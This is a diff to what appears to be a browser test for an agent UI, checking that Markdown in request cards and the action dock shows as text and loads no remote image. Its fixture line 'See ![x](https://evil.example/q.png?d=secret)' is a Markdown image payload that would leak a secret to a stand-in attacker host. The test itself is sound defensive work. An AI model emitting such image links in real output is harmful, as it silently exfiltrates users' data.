@@ -170,9 +170,10 @@ test('nothing rendered from Markdown loads a remote image: request cards, the at
   await page.goto(`${m.url}/#v=agent&s=${worker.id}`)
   // On a desktop the request is a card of the Actions pane: its body is text (only **bold** drawn).
   await expect(page.getByTestId('catchup-pane').getByTestId('cu-question')).toContainText('See ![x](https://evil.example/q.png?d=secret)')
-  // The answer bar of a narrower window draws the Markdown, without the image.
+  // A narrower window answers in the dock: its card's body is text too (behind Why?).
   await page.setViewportSize({ width: 1000, height: 900 })
-  await expect(page.getByTestId('question-card').first()).toContainText('remote image not shown')
+  await page.getByTestId('action-dock').getByTestId('cu-why').click()
+  await expect(page.getByTestId('action-dock').getByTestId('cu-question')).toContainText('See ![x](https://evil.example/q.png?d=secret)')
   await page.setViewportSize({ width: 1500, height: 900 })
   await page.getByRole('button', { name: /(Open|View) notes\.md/ }).first().click()
   const viewer = page.getByTestId('attachment-viewer')
